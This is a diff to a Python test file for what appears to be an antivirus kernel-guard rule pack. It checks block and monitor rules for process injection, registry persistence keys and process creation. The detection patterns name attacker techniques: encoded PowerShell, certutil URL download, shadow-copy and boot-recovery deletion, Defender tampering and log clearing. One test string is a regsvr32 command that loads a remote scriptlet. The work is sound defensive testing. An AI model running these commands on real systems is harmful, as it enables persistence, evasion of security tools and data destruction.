@@ -6,6 +6,7 @@ import os
 import pytest
 
 from dreamav.guard.api_defense import ApiDefenseManager
+from dreamav.guard import apiguard_rulepack as rulepack
 from dreamav.guard.kernel_api_guard import (
     KernelApiGuardService,
     builtin_rule_summaries,
@@ -29,8 +30,8 @@ class FakeApiGuardClient:
     def __init__(self, *, version=None, anchor_pid: int = 0,
                  fail_open: int | None = None, fail_set_rules: int | None = None):
         self.version_info = {
-            "abi_version": 1, "driver_version": "1.3.0", "max_rules": 256,
-            "max_events": 128, "event_batch": 16, "callback_mask": 0xF,
+            "abi_version": 1, "driver_version": "1.7.1", "max_rules": 256,
+            "max_events": 128, "event_batch": 16, "callback_mask": 0x3F,
             "max_owners": 2, "events_per_owner": 64,
         }
         if version:
@@ -83,8 +84,9 @@ class FakeApiGuardClient:
             "registry_checks": self.checks["registry"], "registry_blocked": blocked["registry"],
             "process_create_checks": self.checks["process_create"],
             "process_create_blocked": blocked["process_create"],
-            "callback_mask": 0xF, "callback_names": [
-                "process_handle", "thread_handle", "registry", "process_create"],
+            "callback_mask": 0x3F, "callback_names": [
+                "process_handle", "thread_handle", "registry", "process_create",
+                "image_load", "thread_create"],
             "anchor_pid": self.anchor_pid,
             "last_error": 0, "block_owner_mask": 1 if self.mode == "block" else 0,
             "block_owner_mask_hex": "0x00000001" if self.mode == "block" else "0x00000000",
@@ -183,14 +185,25 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
 
     rules = builtin_system_rules()
     assert len(rules) == len(builtin_rule_summaries()) == 224
-    assert sum(1 for r in rules if r["action"] == "block") == 45
+    assert sum(1 for r in rules if r["action"] == "block") == 160
     counts = Counter((r["type"], r["action"]) for r in rules)
-    assert counts[("process_access", "block")] == 2
-    assert counts[("registry", "block")] == 6
-    assert counts[("process_create", "block")] == 37
-    assert counts[("process_access", "monitor")] == 24
-    assert counts[("registry", "monitor")] == 108
-    assert counts[("process_create", "monitor")] == 47
+    assert counts[("process_access", "block")] == 54
+    assert counts[("registry", "block")] == 20
+    assert counts[("process_create", "block")] == 86
+    assert counts[("process_access", "monitor")] == 1
+    assert counts[("registry", "monitor")] == 28
+    assert counts[("process_create", "monitor")] == 18
+    assert counts[("kernel_image", "monitor")] == 7
+    assert counts[("thread_create", "monitor")] == 10
+    assert counts[("kernel_image", "block")] == 0
+    assert counts[("thread_create", "block")] == 0
+    # PROCESS_TERMINATE(0x1) must be in the rule strip mask; otherwise the
+    # driver sees zero intersection for terminate-only opens and both block
+    # and monitor rules silently miss them.
+    assert rulepack.PROCESS_STRIP_MASK & 0x1
+    assert rulepack.PROCESS_STRIP_MASK == 0x7B
+    assert rules[0]["access_mask"] & 0x1
+    assert next(r for r in rules if r["target"] == "lsaiso.exe")["access_mask"] == rulepack.PROCESS_STRIP_MASK
     normalized = ag.normalize_rules(rules)
     assert len(normalized) == 224
     signatures = {
@@ -210,22 +223,560 @@ def test_builtin_rules_are_bounded_low_noise_and_normalizable():
     # Each block rule is a high-confidence single-action target.
     blocked_targets = {str(r["target"]).lower() for r in rules if r["action"] == "block"}
     assert "lsass.exe" in blocked_targets
+    assert "lsaiso.exe" in blocked_targets
+    assert {"winlogon.exe", "services.exe", "wininit.exe", "csrss.exe", "smss.exe"} <= blocked_targets
+    assert {"msmpeng.exe", "mpdefendercoreservice.exe", "securityhealthservice.exe"} <= blocked_targets
+    for target in ("winlogon.exe", "services.exe", "wininit.exe", "csrss.exe", "smss.exe"):
+        assert next(r for r in rules if r["action"] == "block" and r["target"] == target)["access_mask"] == rulepack.PROCESS_STRIP_MASK
+    assert not any(r["type"] == "process_access" and r["action"] == "monitor"
+                   and r["target"] in {"winlogon.exe", "services.exe", "wininit.exe", "csrss.exe", "smss.exe"}
+                   for r in rules)
+    assert rulepack.INJECTION_STRIP_MASK == 0x7A
+    assert rulepack.INJECTION_TARGET_MASK == 0x6A
+    assert rulepack.INJECTION_WRITE_MASK == 0x2A
+    assert rulepack.INJECTION_WRITE_MASK & 0x40 == 0
+    pa_blocks = [r for r in rules if r["type"] == "process_access" and r["action"] == "block"]
+    pa_block_rows = {(r["caller"].lower(), r["target"].lower(), r["access_mask"]) for r in pa_blocks}
+    for caller in ("p*w*sh*.exe", "*script.exe",
+                   "mshta.exe", "rundll32.exe", "regsvr32.exe",
+                   "winword.exe", "excel.exe", "outlook.exe",
+                   "powerpnt.exe", "msaccess.exe", "onenote.exe", "mspub.exe"):
+        assert (caller, "*", rulepack.INJECTION_STRIP_MASK) in pa_block_rows
+    assert not any(c in ("powershell.exe", "pwsh.exe", "powershell_ise.exe")
+                   for c, _, _ in pa_block_rows)
+    for caller in ("msedge*.exe", "chrome.exe", "python*.exe", "node.exe",
+                   "w3wp.exe", "installutil.exe", "msbuild.exe",
+                   "regasm.exe", "regsvcs.exe", "msiexec.exe", "explorer.exe"):
+        assert (caller, "*", rulepack.INJECTION_WRITE_MASK) in pa_block_rows
+        assert (caller, "*", rulepack.INJECTION_TARGET_MASK) not in pa_block_rows
+    # Fused basename patterns replace separate per-binary rules.
+    for old in ("wscript.exe", "cscript.exe", "msedge.exe"):
+        assert old not in {c for c, _, _ in pa_block_rows}
+    assert "python.exe" not in {c for c, _, _ in pa_block_rows}
+    assert "pythonw.exe" not in {c for c, _, _ in pa_block_rows}
+    for caller in (r"*\Users\Public\*", r"*\Downloads\*"):
+        assert (caller.lower(), "*", rulepack.INJECTION_STRIP_MASK) in pa_block_rows
+    # Fused: a single *\Temp\* path caller rule covers Windows\Temp and
+    # AppData\Local\Temp and any other Temp staging directory.
+    assert (r"*\temp\*", "*", rulepack.INJECTION_WRITE_MASK) in pa_block_rows
+    assert not any(c.lower() in (r"*\windows\temp\*", r"*\appdata\local\temp\*")
+                   for c, _, _ in pa_block_rows)
+    injection_targets = (
+        "dwm.exe", "Sense*.exe", "SgrmBroker.exe",
+        "Spp*.exe", "taskhostw.exe", "runtimebroker.exe",
+        "sihost.exe", "svchost.exe", "Search*.exe", "wmiprvse.exe", "spoolsv.exe",
+        "MpCmdRun.exe", "NisSrv.exe",
+        "LogonUI.exe", "userinit.exe", "Consent.exe", "smartscreen.exe",
+        "LockApp.exe",
+    )
+    for target in injection_targets:
+        assert ("*", target.lower(), rulepack.INJECTION_TARGET_MASK) in pa_block_rows
+    for fused in ("Sense*.exe", "Spp*.exe", "Search*.exe"):
+        assert ("*", fused.lower(), rulepack.INJECTION_TARGET_MASK) in pa_block_rows
+    for removed in ("senseir.exe", "sensecncproxy.exe", "sppsvc.exe",
+                    "sppextcomobj.exe", "searchindexer.exe", "searchprotocolhost.exe"):
+        assert ("*", removed, rulepack.INJECTION_TARGET_MASK) not in pa_block_rows
+    assert {r["target"].lower() for r in rules
+            if r["type"] == "process_access" and r["action"] == "monitor"} == {
+        "explorer.exe",
+    }
+    assert ("*", "svchost.exe", rulepack.INJECTION_TARGET_MASK) in pa_block_rows
+    # Narrow blocks stay ahead of broad monitors in rule order.  Driver 1.7.1
+    # also skips rules whose access mask does not intersect DesiredAccess, so a
+    # zero-intersection rule can no longer shadow a later rule in the tenant.
+    first_caller = next(i for i, r in enumerate(pa_blocks) if r["caller"] != "*")
+    last_caller = max(i for i, r in enumerate(pa_blocks) if r["caller"] != "*")
+    first_injection_target = min(
+        i for i, r in enumerate(pa_blocks)
+        if r["caller"] == "*" and r["access_mask"] == rulepack.INJECTION_TARGET_MASK
+    )
+    assert all(r["access_mask"] == rulepack.PROCESS_STRIP_MASK
+               for r in pa_blocks[:first_caller])
+    full_caller_count = (len(rulepack._INJECTION_CALLERS_FULL)
+                         + len(rulepack._INJECTION_CALLER_PATHS_FULL))
+    assert all(r["access_mask"] == rulepack.INJECTION_STRIP_MASK
+               for r in pa_blocks[first_caller:first_caller + full_caller_count])
+    assert all(r["access_mask"] == rulepack.INJECTION_STRIP_MASK
+               for r in pa_blocks[first_caller:last_caller + 1]
+               if r["caller"] in rulepack._INJECTION_CALLERS_FULL)
+    assert last_caller < first_injection_target
     assert any("image file execution options" in t.lower() for t in blocked_targets)
     assert any(t.endswith(r"\ms-settings\shell\open\command") for t in blocked_targets)
     assert any(t.endswith(r"\mscfile\shell\open\command") for t in blocked_targets)
+    assert any(t.endswith(r"\exefile\shell\*\command") for t in blocked_targets)
+    assert not any(t.endswith(r"\exefile\shell\runas\command") for t in blocked_targets)
+    assert not any(t.endswith(r"\exefile\shell\open\command") for t in blocked_targets)
+    assert any(t.endswith(r"\ms-msdt\shell\open\command") for t in blocked_targets)
+    assert any(t.endswith(r"\search-ms\shell\open\command") for t in blocked_targets)
+    assert any(t.endswith(r"\folder\shell\open\command") for t in blocked_targets)
+    assert any("silentprocessexit" in t.lower() for t in blocked_targets)
     assert sum(1 for r in rules if r["action"] == "block"
-               and str(r["target"]).lower() == "schtasks.exe") == 2
+               and str(r["target"]).lower() == "schtasks.exe") == 3
+    assert not any(r["type"] == "process_create" and r["action"] == "block"
+                   and r["target"] == "schtasks.exe" and r["value"] == "* -enc*"
+                   for r in rules)
+    assert sum(1 for r in rules if r["action"] == "block"
+               and str(r["target"]).lower() == "sc.exe") == 12
+    assert sum(1 for r in rules if r["action"] == "block"
+               and str(r["target"]).lower() == "wbadmin.exe") == 2
+    assert sum(1 for r in rules if r["action"] == "block"
+               and str(r["target"]).lower() == "bcdedit.exe") == 4
     assert "vssadmin.exe" in blocked_targets
     # Registry value rules must target the value's owning key (no stray trailing \*),
     # otherwise driver wildcard matching never sees Run/Winlogon/Lsa writes.
     targets = {str(r["target"]) for r in rules}
     assert r"HKLM\SYSTEM\CurrentControlSet\Control\Lsa*" in targets
-    assert r"HKLM\SOFTWARE\Policies\Microsoft\Windows Defender*" in targets
-    assert r"HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Run*" in targets
-    assert r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run*" in targets
+    assert r"HKLM\SOFTWARE\*Microsoft\Windows Defender*" in targets
+    assert r"HKLM\SOFTWARE\*Microsoft\Windows\CurrentVersion\*Run*" in targets
+    assert r"HKU\*\Software\Microsoft\Windows\CurrentVersion\*Run*" in targets
     assert r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" in targets
+    assert r"HKLM\SYSTEM\CurrentControlSet\Control\Session Manager*" in targets
+    assert r"HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Schedule\TaskCache*" in targets
+    assert r"HKLM\SYSTEM\CurrentControlSet\Control\Print\Monitors*" in targets
+    assert r"HKLM\SOFTWARE\*Microsoft\Windows\CurrentVersion\Explorer\Browser Helper Objects*" in targets
     assert r"HKLM\SYSTEM\CurrentControlSet\Services\*" in targets
-    assert r"HKCU\Software\Classes\CLSID\*\*Server32" in targets
+    assert r"\Registry\*\*Classes\*CLSID\*\*Server32" in targets
+    assert r"\Registry\Machine\*\*Firewall*" in targets
+    # Round 14 fusions/drops: old split COM Server32 and firewall monitors,
+    # plus low-value CurVer / ExtensionInstallForcelist monitors, are gone.
+    for retired_target in (
+        r"HKU\*\Software\Classes\CLSID\*\*Server32",
+        r"HKLM\SOFTWARE\Classes\*CLSID\*\*Server32",
+        r"HKU\*\Software\Classes\ms*\CurVer",
+        r"HKLM\SOFTWARE\Policies\*\ExtensionInstallForcelist*",
+        r"HKLM\SOFTWARE\Policies\Microsoft\WindowsFirewall*",
+        r"HKLM\SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy*",
+    ):
+        assert retired_target not in targets
+    assert r"HKLM\SAM*" in targets and r"\Registry\*" in targets
+    assert r"HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\AppCertDlls" in targets
+    appcert = next(r for r in rules if r["type"] == "registry"
+                   and r["target"].lower().endswith(r"\session manager\appcertdlls"))
+    assert appcert["action"] == "block"
+    # Winlogon Userinit value write is blocked; whole Winlogon key remains monitored.
+    userinit_block = next(r for r in rules if r["type"] == "registry"
+                          and r["action"] == "block"
+                          and r["target"].endswith(r"\CurrentVersion\Winlogon"))
+    assert userinit_block["value"] == "Userinit"
+    assert userinit_block["operations"] == ["set_value"]
+    assert any(r["type"] == "registry" and r["action"] == "monitor"
+               and r["target"].endswith(r"\CurrentVersion\Winlogon") for r in rules)
+    # AppInit_DLLs/LoadAppInit_DLLs value write is blocked; COM per-user TreatAs
+    # is blocked (no longer monitor-only).
+    appinit_block = next(r for r in rules if r["type"] == "registry"
+                         and r["action"] == "block"
+                         and r["value"] == "*AppInit_DLLs*")
+    assert appinit_block["operations"] == ["set_value"]
+    assert appinit_block["target"] == r"HKLM\SOFTWARE\*Microsoft\Windows NT\CurrentVersion\Windows"
+    assert r"HKU\*\Software\Classes\CLSID\*\TreatAs" in targets
+    treatas = next(r for r in rules if r["type"] == "registry"
+                   and r["target"] == r"HKU\*\Software\Classes\CLSID\*\TreatAs")
+    assert treatas["action"] == "block"
+    # No built-in rule may use HKCU: the client expands HKCU only to the
+    # uploading process SID, missing other users and SYSTEM service contexts.
+    assert not any(str(r.get("target", "")).upper().startswith("HKCU\\") for r in rules)
+    normalized_targets = {r["target"] for r in normalized if r["type"] == ag.RULE_REGISTRY}
+    assert r"\Registry\User\*\Software\Microsoft\Windows\CurrentVersion\*Run*" in normalized_targets
+    # HKU\* expands to a wildcard over every loaded user hive, so a built-in
+    # rule also matches a different logged-in user's SID (not just the uploader).
+    import fnmatch
+    assert fnmatch.fnmatchcase(
+        r"\registry\user\s-1-5-21-9999-1001\software\microsoft\windows\currentversion\run",
+        r"\registry\user\*\software\microsoft\windows\currentversion\*run*",
+    )
+    assert fnmatch.fnmatchcase(
+        r"\registry\user\s-1-5-21-9999-1001\software\microsoft\windows\currentversion\policies\explorer\run",
+        r"\registry\user\*\software\microsoft\windows\currentversion\*run*",
+    )
+    # High-confidence parent/script-host chains stay ahead of monitor rules.
+    process_create_blocks = {(r["caller"].lower(), r["target"].lower(), r["value"].lower())
+                             for r in rules if r["type"] == "process_create" and r["action"] == "block"}
+    assert ("lsass.exe", "*", "*") in process_create_blocks
+    for caller in ("winword.exe", "excel.exe", "outlook.exe", "msedge*.exe", "chrome.exe"):
+        assert (caller, "p*w*sh*.exe", "* -enc*") in process_create_blocks
+    assert ("msedge.exe", "p*w*sh*.exe", "* -enc*") not in process_create_blocks
+    # PowerShell Desktop + PowerShell 7 fused onto one target basename wildcard.
+    assert ("*", "p*w*sh*.exe", "*win32_shadowcopy*delete*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*set-mppreference*-disable*$true*") in process_create_blocks
+    assert not any(t in ("powershell.exe", "pwsh.exe") for _, t, _ in process_create_blocks)
+    for bcd in ("*deletevalue*recoveryenabled*", "*deletevalue*bootstatuspolicy*"):
+        assert ("*", "bcdedit.exe", bcd) in process_create_blocks
+    for caller in ("winlogon.exe", "spoolsv.exe"):
+        assert (caller, "mshta.exe", "*") in process_create_blocks
+        assert (caller, "rundll32.exe", "*") in process_create_blocks
+        assert (caller, "*script.exe", "*") in process_create_blocks
+        assert (caller, "wscript.exe", "*") not in process_create_blocks
+    for target in ("cmd.exe", "p*w*sh*.exe", "*script.exe", "mshta.exe", "rundll32.exe"):
+        assert ("services.exe", target, "*") in process_create_blocks
+    assert ("services.exe", "wscript.exe", "*") not in process_create_blocks
+    for target in ("cmd.exe", "p*w*sh*.exe", "*script.exe", "mshta.exe",
+                   "regsvr32.exe", "rundll32.exe"):
+        assert ("svchost.exe", target, "*") in process_create_blocks
+    assert ("svchost.exe", "wscript.exe", "*") not in process_create_blocks
+    assert ("*script.exe", "p*w*sh*.exe", "* -enc*") in process_create_blocks
+    assert ("mshta.exe", "p*w*sh*.exe", "* -enc*") in process_create_blocks
+    assert ("winlogon.exe", "p*w*sh*.exe", "*") in process_create_blocks
+    assert ("spoolsv.exe", "p*w*sh*.exe", "*") in process_create_blocks
+    assert not any(c in ("wscript.exe", "cscript.exe") for c, _, _ in process_create_blocks)
+    assert ("*", "p*w*sh*.exe", "*set-mppreference*-disable*") not in process_create_blocks
+    # Defender tamper actions upgraded from monitor to block.
+    assert ("*", "sc.exe", "*stop*wscsvc*") in process_create_blocks
+    assert ("*", "sc.exe", "*stop*securityhealthservice*") in process_create_blocks
+    assert ("*", "sc.exe", "*delete*securityhealthservice*") in process_create_blocks
+    assert ("*", "sc.exe", "*config*wscsvc*start*=*disabled*") in process_create_blocks
+    assert ("*", "sc.exe", "*config*securityhealthservice*start*=*disabled*") in process_create_blocks
+    assert ("*", "taskkill.exe", "*mssense.exe*") in process_create_blocks
+    assert ("*", "net*.exe", "*stop*windefend*") in process_create_blocks
+    # Taskkill blocks for MsMpEng / SecurityHealthService were retired because
+    # process_access 0x7B already blocks terminate handles from every caller.
+    assert ("*", "taskkill.exe", "*msmpeng.exe*") not in process_create_blocks
+    assert ("*", "taskkill.exe", "*securityhealthservice.exe*") not in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*stop-service*windefend*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*set-service*windefend*disabled*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*set-service*disabled*windefend*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*set-service*windefend*stop*") in process_create_blocks
+    assert ("*", "p*w*sh*.exe", "*set-service*windefend*") not in process_create_blocks
+    # Round 14: service/COM-host chains missing from earlier child blocks.
+    assert ("winlogon.exe", "regsvr32.exe", "*") in process_create_blocks
+    assert ("services.exe", "regsvr32.exe", "*") in process_create_blocks
+    assert ("*", "wmic.exe", "*process*call*create*p*w*sh* -enc*") in process_create_blocks
+    assert ("*", "certutil.exe", "*-urlcache*http*") in process_create_blocks
+    assert ("*", "reg.exe", r"*delete*microsoft\windows defender*") in process_create_blocks
+    for suffix in (r"\users\public\*", r"\windows\temp\*", r"\downloads\*", r"\appdata\*"):
+        assert ("*", "sc.exe", "*binpath*" + suffix) in process_create_blocks
+    # Office macros spawning mshta / script hosts are blocked for Word/Excel/Outlook.
+    for caller, target in (
+        ("winword.exe", "mshta.exe"), ("winword.exe", "*script.exe"),
+        ("excel.exe", "mshta.exe"), ("excel.exe", "*script.exe"),
+        ("outlook.exe", "mshta.exe"),
+    ):
+        assert (caller, target, "*") in process_create_blocks
+    assert ("winword.exe", "wscript.exe", "*") not in process_create_blocks
+    assert ("excel.exe", "wscript.exe", "*") not in process_create_blocks
+    assert ("*", "mshta.exe", r"*\users\public\*") in process_create_blocks
+    assert ("*", "rundll32.exe", r"*\users\public\*") in process_create_blocks
+    assert ("*", "rundll32.exe", r"*\downloads\*") in process_create_blocks
+    assert ("*", "*script.exe", r"*\users\public\*") in process_create_blocks
+    assert ("*", "*script.exe", r"*\downloads\*") in process_create_blocks
+    assert not any(t in ("cscript.exe", "wscript.exe") for _, t, _ in process_create_blocks)
+    # Fused process_create value rules: http(s) and javascript:/vbscript: each
+    # collapse to one wildcard; downloads staging is blocked for these hosts.
+    assert ("*", "mshta.exe", "*http*//*") in process_create_blocks
+    assert ("*", "mshta.exe", "*script:*") in process_create_blocks
+    assert ("*", "regsvr32.exe", "*/i:*http*") in process_create_blocks
+    assert fnmatch.fnmatchcase('regsvr32 /i:"https://x/a.sct" scrobj.dll',
+                               "*/i:*http*")
+    for target in ("mshta.exe", "*script.exe", "regsvr32.exe", "schtasks.exe", "rundll32.exe"):
+        assert ("*", target.lower(), r"*\downloads\*") in process_create_blocks
+    assert ("*", "schtasks.exe", r"*\windows\temp\*") in process_create_blocks
+    # Rundll32 from Windows\Temp is neither blocked nor monitored (installer
+    # noise); Downloads is blocked above.
+    assert not any(r["type"] == "process_create"
+                   and r["action"] == "block"
+                   and r["target"] == "rundll32.exe" and r["value"] == r"*\windows\temp\*"
+                   for r in rules)
+    pc_monitors = {(r["target"].lower(), r["value"].lower(), r["caller"].lower())
+                   for r in rules if r["type"] == "process_create" and r["action"] == "monitor"}
+    assert not any(t == "rundll32.exe" and v == r"*\windows\temp\*" for t, v, _ in pc_monitors)
+    assert ("p*w*sh*.exe", "*set-mppreference*-disable*", "*") in pc_monitors
+    assert ("p*w*sh*.exe", r"*\downloads\*", "*") in pc_monitors
+    assert ("p*w*sh*.exe", r"*\users\public\*", "*") in pc_monitors
+    assert ("p*w*sh*.exe", r"*\windows\temp\*", "*") in pc_monitors
+    assert not any(t == "powershell.exe" and v == "*downloadstring*" for t, v, _ in pc_monitors)
+    assert not any(t in ("powershell.exe", "pwsh.exe") for t, _, _ in pc_monitors)
+    assert ("*", "auditpol.exe", "*/clear*") in process_create_blocks
+    assert ("*", "vssadmin.exe", "*delete*shadows *") in process_create_blocks
+    assert not any(t == "vssadmin.exe" and v == "*delete*shadows*"
+                   for _, t, v in ((r["caller"], r["target"], r["value"]) for r in rules
+                                   if r["type"] == "process_create" and r["action"] == "block"))
+    assert ("fsutil.exe", "*usn*deletejournal*", "*") in pc_monitors
+    assert ("wevtutil.exe", "* cl*", "*") in pc_monitors
+    assert ("disk*.exe", "*", "*") in pc_monitors
+    assert not any(t in ("diskshadow.exe", "diskpart.exe") for t, _, _ in pc_monitors)
+    assert ("p*w*sh*.exe", "*iex*", "*") in pc_monitors
+    assert ("p*w*sh*.exe", "*netfirewallprofile*enabled*false*", "*") in pc_monitors
+    assert not any("net.firewallprofile" in v for _, v, _ in pc_monitors)
+    assert ("*.exe", "*", "w3wp.exe") in pc_monitors
+    assert not any(c == "w3wp.exe" and t != "*.exe" for t, _, c in pc_monitors)
+    # net1.exe bypass closed by fusing net.exe and net1.exe onto net*.exe.
+    assert ("net*.exe", "*user* /add*", "*") in pc_monitors
+    assert ("net*.exe", "*localgroup*administrators* /add*", "*") in pc_monitors
+    assert not any(t == "net.exe" for t, _, _ in pc_monitors)
+    # URL-cache monitor retired: the HTTP(S) form is now blocked and non-HTTP
+    # urlcache usage is too rare to justify a slot.
+    assert not any(t == "certutil.exe" for t, _, _ in pc_monitors)
+    assert not any(t == "taskkill.exe" and "sense" in v for t, v, _ in pc_monitors)
+    assert not any(t == "sc.exe" and ("wscsvc" in v or "securityhealthservice" in v)
+                   for t, v, _ in pc_monitors)
+    assert not any(t == "certutil.exe" and "decodehex" in v for t, v, _ in pc_monitors)
+    # Trimmed low-value registry monitors stay out of the shipped rule pack.
+    reg_monitor_keys = {(r["target"].lower(), str(r.get("value", "")).lower())
+                        for r in rules if r["type"] == "registry" and r["action"] == "monitor"}
+    for dropped in (
+        r"hklm\software\microsoft\windows\currentversion\policies\explorer\run*",
+        r"hku\*\software\microsoft\windows nt\currentversion\windows",
+        r"hklm\system\currentcontrolset\services\*\parameters",
+        r"hku\*\software\microsoft\windows\currentversion\policies\system",
+        r"hklm\software\policies\microsoft\windows\applocker",
+        r"hklm\software\microsoft\windows defender security center*",
+        r"hku\*\software\classes\clsid\*\treatas",
+        r"hku\*\software\google\chrome\nativemessaginghosts*",
+        r"hklm\software\microsoft\edge\nativemessaginghosts*",
+    ):
+        assert (dropped, "") not in reg_monitor_keys
+    # 8th round: low-value monitors removed / merged into stronger rules.
+    for dropped_round8 in (
+        r"hklm\software\microsoft\windows nt\currentversion\appcompatflags\layers*",
+        r"hklm\software\google\chrome\nativemessaginghosts*",
+        r"hklm\software\microsoft\wbem\ess*",
+        r"hklm\software\microsoft\wbem\cimom",
+    ):
+        assert (dropped_round8, "") not in reg_monitor_keys
+    # 9th round: retired / merged monitors removed from the shipped rule pack.
+    for dropped_round9 in (
+        r"hklm\software\microsoft\windows security health*",
+        r"hku\*\software\classes\ms-officecmd\shell\open\command",
+    ):
+        assert (dropped_round9, "") not in reg_monitor_keys
+    # Round 14: low-value registry monitors retired to fund service tamper
+    # blocks and higher-signal process monitors.
+    for dropped_round14 in (
+        r"hklm\software\policies\*\extensioninstallforcelist*",
+        r"hku\*\software\classes\ms*\curver",
+    ):
+        assert (dropped_round14, "") not in reg_monitor_keys
+    # 10th round: Windows key / Active Setup / Session Manager Environment
+    # specific monitors folded or removed; value-specific IFEO monitors folded
+    # into one whole-IFEO monitor.
+    for dropped_round10 in (
+        r"hklm\software\*microsoft\windows nt\currentversion\windows",
+        r"hklm\software\microsoft\active setup\installed components*",
+    ):
+        assert (dropped_round10, "") not in reg_monitor_keys
+    assert (r"hklm\system\currentcontrolset\control\session manager", "") not in reg_monitor_keys
+    assert (r"hklm\system\currentcontrolset\control\session manager\environment", "") not in reg_monitor_keys
+    assert (r"hklm\system\currentcontrolset\control\session manager*", "") in reg_monitor_keys
+    ifeo_key = (r"hklm\software\*microsoft\windows nt\currentversion\image file execution options\*", "")
+    assert ifeo_key in reg_monitor_keys
+    assert (ifeo_key[0], "globalflag") not in reg_monitor_keys
+    assert (ifeo_key[0], "verifierdlls") not in reg_monitor_keys
+    assert (r"hklm\software\microsoft\windows nt\currentversion\schedule\taskcache*", "") in reg_monitor_keys
+    assert (r"hklm\system\currentcontrolset\control\print\monitors*", "") in reg_monitor_keys
+    assert (r"hklm\software\*microsoft\windows\currentversion\explorer\browser helper objects*", "") in reg_monitor_keys
+    # 11th round: Startup folder redirection monitor replaces certutil decodehex.
+    assert (r"\registry\*\*software\microsoft\windows\currentversion\explorer\user shell folders",
+            "*startup*") in reg_monitor_keys
+    assert not any(t == "certutil.exe" and v == "*-decodehex*" for t, v, _ in pc_monitors)
+    # Value-specific DllName monitor retained; ServiceDll is covered by the
+    # wildcard Services\* rule, so the redundant Parameters copy was dropped.
+    assert (r"hklm\system\currentcontrolset\services\*\parameters", "servicedll") not in reg_monitor_keys
+    assert (r"hklm\system\currentcontrolset\services\*\parameters", "dllname") in reg_monitor_keys
+    assert (r"hklm\system\currentcontrolset\services\*", "servicedll") in reg_monitor_keys
+    # Fused registry monitor patterns: one wildcard rule now covers both the
+    # native and WOW6432Node / per-user variants.  Use fnmatch as a proxy for
+    # the driver's case-insensitive wildcard matcher (no [] in these rules).
+    import fnmatch
+
+    def _wc(pattern: str, text: str) -> bool:
+        return fnmatch.fnmatchcase(text.lower(), pattern.lower())
+
+    norm_reg_monitor_targets = {
+        r["target"].lower() for r in normalized
+        if r["type"] == ag.RULE_REGISTRY and r["action"] == ag.ACTION_MONITOR
+    }
+    fused_monitor_cases = [
+        (r"\registry\machine\software\*microsoft\windows\currentversion\*run*",
+         r"\Registry\Machine\SOFTWARE\Microsoft\Windows\CurrentVersion\Run",
+         r"\Registry\Machine\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\Run"),
+        (r"\registry\machine\software\*microsoft\windows\currentversion\*run*",
+         r"\Registry\Machine\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\Run",
+         r"\Registry\Machine\SOFTWARE\WOW6432Node\Microsoft\Windows\CurrentVersion\RunOnce"),
+        (r"\registry\*\*classes\*clsid\*\*server32",
+         r"\Registry\Machine\SOFTWARE\Classes\CLSID\{11111111-2222-3333-4444-555555555555}\InprocServer32",
+         r"\Registry\Machine\SOFTWARE\Classes\WOW6432Node\CLSID\{11111111-2222-3333-4444-555555555555}\InprocServer32"),
+        (r"\registry\*\*classes\*clsid\*\*server32",
+         r"\Registry\User\S-1-5-21-1\Software\Classes\CLSID\{11111111-2222-3333-4444-555555555555}\InprocServer32",
+         r"\Registry\Machine\SOFTWARE\Classes\CLSID\{11111111-2222-3333-4444-555555555555}\LocalServer32"),
+        (r"\registry\machine\*\*firewall*",
+         r"\Registry\Machine\SOFTWARE\Policies\Microsoft\WindowsFirewall\DomainProfile",
+         r"\Registry\Machine\SYSTEM\CurrentControlSet\Services\SharedAccess\Parameters\FirewallPolicy\StandardProfile"),
+        (r"\registry\machine\software\*microsoft\windows defender*",
+         r"\Registry\Machine\SOFTWARE\Microsoft\Windows Defender\Exclusions",
+         r"\Registry\Machine\SOFTWARE\Policies\Microsoft\Windows Defender"),
+    ]
+    for pattern, native_text, wow_text in fused_monitor_cases:
+        assert pattern in norm_reg_monitor_targets, pattern
+        assert _wc(pattern, native_text), (pattern, native_text)
+        assert _wc(pattern, wow_text), (pattern, wow_text)
+    assert r"\registry\user\*\software\classes\clsid\*\*server32" not in norm_reg_monitor_targets
+    assert r"\registry\user\*\software\classes\ms*\curver" not in norm_reg_monitor_targets
+    # W*d* fused monitor covers WinDefend, WdBoot, WdFilter and other Wd services.
+    wd_pattern = r"\registry\machine\system\currentcontrolset\services\w*d*"
+    assert wd_pattern in norm_reg_monitor_targets
+    assert _wc(wd_pattern, r"\Registry\Machine\SYSTEM\CurrentControlSet\Services\WinDefend")
+    assert _wc(wd_pattern, r"\Registry\Machine\SYSTEM\CurrentControlSet\Services\WdBoot")
+    assert _wc(wd_pattern, r"\Registry\Machine\SYSTEM\CurrentControlSet\Services\WdFilter")
+    # WBEM wildcard fusion covers both WBEM\ESS and Wbem\CIMOM.
+    wbem_pattern = r"\registry\machine\software\microsoft\wbem\*"
+    assert wbem_pattern in norm_reg_monitor_targets
+    assert _wc(wbem_pattern, r"\Registry\Machine\SOFTWARE\Microsoft\WBEM\ESS\Test")
+    assert _wc(wbem_pattern, r"\Registry\Machine\SOFTWARE\Microsoft\Wbem\CIMOM")
+    # 9th round fusions: HKU CurrentVersion *Run* covers Run and Policies\Explorer\Run;
+    # native \Registry\*\*Software... covers HKLM and HKU Command Processor AutoRun;
+    # Services\* ServiceDll covers both Services\X and Services\X\Parameters.
+    hku_run = r"\registry\user\*\software\microsoft\windows\currentversion\*run*"
+    assert hku_run in norm_reg_monitor_targets
+    assert _wc(hku_run, r"\Registry\User\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Run")
+    assert _wc(hku_run, r"\Registry\User\S-1-5-21-1\Software\Microsoft\Windows\CurrentVersion\Policies\Explorer\Run")
+    cmd_proc = r"\registry\*\*software\microsoft\command processor"
+    assert cmd_proc in norm_reg_monitor_targets
+    assert _wc(cmd_proc, r"\Registry\Machine\Software\Microsoft\Command Processor")
